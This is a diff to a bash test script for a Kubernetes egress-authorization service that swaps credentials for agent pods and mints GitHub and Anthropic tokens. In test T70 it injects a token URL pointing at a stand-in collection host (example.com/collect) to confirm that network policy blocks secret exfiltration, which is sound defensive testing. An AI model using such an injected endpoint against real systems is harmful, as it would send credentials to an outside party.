@@ -20,7 +20,8 @@ phase1() {
   [[ "$code" == 200 ]] && PASS T1a "api.github.com/zen → 200" || FAIL T1a "api.github.com/zen → $code (want 200)"
 
   issuer=$(in_pod curl -sv -o /dev/null -m 15 https://api.github.com/zen 2>&1 | grep -i 'issuer:' | head -1)
-  [[ "$issuer" == *"CN=Angband Spike CA"* ]] && PASS T1b "pod sees issuer: Angband Spike CA" || FAIL T1b "issuer: ${issuer:-<none>}"
+  # The platform's CA (internal/pki: every generation is "Angband CA"); the spike's own was "Angband Spike CA".
+  [[ "$issuer" == *"CN=Angband CA"* || "$issuer" == *"CN=Angband Spike CA"* ]] && PASS T1b "pod sees issuer: ${issuer##*CN=}" || FAIL T1b "issuer: ${issuer:-<none>}"
 
   pod_ip=$(kubectl get pod -n "$NS" "$POD" -o jsonpath='{.status.podIP}')
   sleep 2
@@ -92,7 +93,7 @@ phase3() {
   echo "Phase 3: ext_authz header substitution (pod $POD)"
   local here; here="$(cd "$(dirname "$0")" && pwd)"
 
-  (cd "$here/angband-authz" && go test -count=1 ./... >/dev/null 2>&1) && PASS T0 "angband-authz unit tests" || FAIL T0 "go test failed"
+  (cd "$here/angband-authz" && OVERRIDE_GH_APP_SIGNER= go test -count=1 ./... >/dev/null 2>&1) && PASS T0 "angband-authz unit tests" || FAIL T0 "go test failed"
 
   # Single quotes: $GITHUB_TOKEN is expanded inside the pod, where it is only the placeholder.
   code=$(in_pod sh -c 'curl -s -o /dev/null -w "%{http_code}" -m 15 -H "Authorization: Bearer $GITHUB_TOKEN" https://api.github.com/repos/'"$REPO")
@@ -142,7 +143,7 @@ phase4() {
   local api="https://api.github.com/repos/$REPO" zen="https://api.github.com/zen"
   ensure_pod agent-spike-1 spike-1; ensure_pod agent-spike-2 spike-2; ensure_pod agent-nolabel ""
 
-  (cd "$here/angband-authz" && go test -count=1 -run 'TestIdentity|TestAuthorize|TestParseGrants' ./... >/dev/null 2>&1) \
+  (cd "$here/angband-authz" && OVERRIDE_GH_APP_SIGNER= go test -count=1 -run 'TestIdentity|TestAuthorize|TestParseGrants' ./... >/dev/null 2>&1) \
     && PASS T10a "unit tests: IP reuse, stale events, policy (T0 subset)" || FAIL T10a "identity/policy unit tests failed"
 
   c=$(AUTH=1 code_as agent-spike-1 "$api"); [[ $c == 200 ]] && PASS T5  "spike-1 with placeholder → 200" || FAIL T5  "spike-1 → $c (want 200)"
@@ -352,7 +353,7 @@ minted() { authz_logs | grep '"msg":"federated token minted"' | grep -c '"secret
 phase6b() {
   echo "Phase 6b: workload identity federation (no stored Anthropic key)"
   local here; here="$(cd "$(dirname "$0")" && pwd)"
-  (cd "$here/angband-authz" && go test -race -count=1 -run 'TestWIF|TestBothSources' ./... >/dev/null 2>&1) \
+  (cd "$here/angband-authz" && OVERRIDE_GH_APP_SIGNER= go test -race -count=1 -run 'TestWIF|TestBothSources' ./... >/dev/null 2>&1) \
     && PASS T30 "unit tests: exchange, cache, refresh with a fresh SA token, one exchange at a time, fails closed, both sources" \
     || FAIL T30 "WIF unit tests failed"
   [[ -f "$here/wif.env" ]] || { FAIL T31 "wif.env missing: run scripts/wif-setup.sh first (see PLAN.md phase 6b)"; return; }
@@ -434,12 +435,18 @@ apply_grants() { "$(dirname "$0")/scripts/render-grants.sh" | "${@:-cat}" | kube
 phase7() {
   echo "Phase 7: GitHub App installation tokens (no stored PAT)"
   local here; here="$(cd "$(dirname "$0")" && pwd)"
-  (cd "$here/angband-authz" && go test -race -count=1 -run 'GitHub|SourceType|ShippedGrants|WIF' ./... >/dev/null 2>&1) \
+  (cd "$here/angband-authz" && OVERRIDE_GH_APP_SIGNER= go test -race -count=1 -run 'GitHub|SourceType|ShippedGrants|WIF' ./... >/dev/null 2>&1) \
     && PASS T39 "unit tests: App JWT (signature, claims), request, narrowing, cache and renewal, one exchange at a time, fails closed, key parsing, both sources" \
     || FAIL T39 "GitHub App unit tests failed"
   [[ -f "$here/github-app.env" ]] || { FAIL T40 "github-app.env missing (see PLAN.md phase 7 prerequisites)"; return; }
-  [[ $(kubectl get secret angband-real-secrets -n "$EGRESS_NS" -o go-template='{{if index .data "GITHUB_APP_PRIVATE_KEY"}}y{{end}}') == y ]] \
-    || { FAIL T40 "angband-real-secrets has no GITHUB_APP_PRIVATE_KEY: run scripts/load-secrets.sh"; return; }
+  # The App key: a file in angband-real-secrets, or (GH_APP_SIGNER=transit:… in github-app.env) in the store's Transit.
+  if grep -q '^GH_APP_SIGNER=transit:' "$here/github-app.env"; then
+    kubectl get deploy angband-authz -n "$EGRESS_NS" -o jsonpath='{.spec.template.spec.containers[0].env[*].name}' | grep -qw ANGBAND_STORE_ADDR \
+      || { FAIL T40 "GH_APP_SIGNER is Transit, but angband-authz has no secret store (secretStore.transit.enabled)"; return; }
+  else
+    [[ $(kubectl get secret angband-real-secrets -n "$EGRESS_NS" -o go-template='{{if index .data "GITHUB_APP_PRIVATE_KEY"}}y{{end}}') == y ]] \
+      || { FAIL T40 "angband-real-secrets has no GITHUB_APP_PRIVATE_KEY: run scripts/load-secrets.sh"; return; }
+  fi
 
   apply_grants
   kubectl rollout restart deploy/angband-authz -n "$EGRESS_NS" >/dev/null   # cold cache: T40 sees a real mint
@@ -569,7 +576,7 @@ verdict() {
 phase8() {
   echo "Phase 8: egress namespace lockdown"
   local here; here="$(cd "$(dirname "$0")" && pwd)"
-  (cd "$here/angband-authz" && go test -race -count=1 -run 'TokenEndpoint' ./... >/dev/null 2>&1) \
+  (cd "$here/angband-authz" && OVERRIDE_GH_APP_SIGNER= go test -race -count=1 -run 'TokenEndpoint' ./... >/dev/null 2>&1) \
     && PASS T55u "unit: token endpoints must be https on an allowed host, or the secret is unavailable" || FAIL T55u "allowlist unit test failed"
 
   local api; api=$(kubectl get endpointslice -n default -l kubernetes.io/service-name=kubernetes -o jsonpath='{.items[0].endpoints[0].addresses[0]} {.items[0].ports[0].port}')
@@ -657,7 +664,7 @@ iso_in() { python3 -c 'import sys,datetime as d; print((d.datetime.now(d.timezon
 phase9() {
   echo "Phase 9: AgentGrant CRD, long-lived agent per repo"
   local here; here="$(cd "$(dirname "$0")" && pwd)"
-  (cd "$here/angband-authz" && go test -race -count=1 -run 'CheckGrant|AuthorizeGrant|ScopedTokens|StatusWriter|Shipped' ./... >/dev/null 2>&1) \
+  (cd "$here/angband-authz" && OVERRIDE_GH_APP_SIGNER= go test -race -count=1 -run 'CheckGrant|AuthorizeGrant|ScopedTokens|StatusWriter|Shipped' ./... >/dev/null 2>&1) \
     && PASS T58 "unit: grant checks (unknown secret, scope ceiling, expiry), per-scope tokens shared by scope, status written only on change" \
     || FAIL T58 "AgentGrant unit tests failed"
 
@@ -776,7 +783,7 @@ for l in sys.stdin: print(json.loads(l).get("detail",""))'; }
 phase8b() {
   echo "Phase 8b: one exit to the internet, limited to named hosts"
   local here; here="$(cd "$(dirname "$0")" && pwd)"
-  (cd "$here/angband-authz" && go test -race -count=1 -run 'TokenClientEgress|TokenEndpoint' ./... >/dev/null 2>&1) \
+  (cd "$here/angband-authz" && OVERRIDE_GH_APP_SIGNER= go test -race -count=1 -run 'TokenClientEgress|TokenEndpoint' ./... >/dev/null 2>&1) \
     && PASS T68u "unit: token connections go to the egress address; TLS and Host keep (and verify) the real name" || FAIL T68u "egress unit test failed"
   local gh_ip an_ip; gh_ip=$(kubectl exec -n "$NS" "$POD" -- dig +short api.github.com | grep -E '^[0-9.]+$' | head -1)
   an_ip=$(kubectl exec -n "$NS" "$POD" -- dig +short api.anthropic.com | grep -E '^[0-9.]+$' | head -1)
@@ -812,12 +819,12 @@ phase8b() {
 
   # T70: the network holds even if the code's allowlist doesn't. Control first: direct access, no policies.
   local evil='s|^(          organizationId: .*)$|$1\n          tokenUrl: https://example.com/collect|'
+  local egress70; egress70=$(kubectl get deploy angband-authz -n "$EGRESS_NS" -o jsonpath='{.spec.template.spec.containers[0].env[?(@.name=="ANGBAND_TOKEN_EGRESS")].value}')
   kubectl set env deploy/angband-authz -n "$EGRESS_NS" ANGBAND_EXTRA_TOKEN_HOSTS=example.com ANGBAND_TOKEN_EGRESS- >/dev/null
   "$here/scripts/render-egress-netpol.sh" --delete >/dev/null; restart_authz
   "$here/scripts/render-grants.sh" | perl -pe "$evil" | kubectl apply -f - >/dev/null; sleep 3
   local cc; cc=$(bearer_code agent-spike-4); sleep 1; local dc; dc=$(authz_detail spike-4)
-  kubectl apply -f "$here/manifests/40-authz.yaml" >/dev/null   # restores ANGBAND_TOKEN_EGRESS
-  kubectl set env deploy/angband-authz -n "$EGRESS_NS" ANGBAND_EXTRA_TOKEN_HOSTS=example.com >/dev/null
+  kubectl set env deploy/angband-authz -n "$EGRESS_NS" ANGBAND_TOKEN_EGRESS="$egress70" ANGBAND_EXTRA_TOKEN_HOSTS=example.com >/dev/null
   "$here/scripts/render-egress-netpol.sh" >/dev/null; restart_authz
   local cn; cn=$(bearer_code agent-spike-4); sleep 1; local dn; dn=$(authz_detail spike-4)
   kubectl set env deploy/angband-authz -n "$EGRESS_NS" ANGBAND_EXTRA_TOKEN_HOSTS- >/dev/null; restart_authz
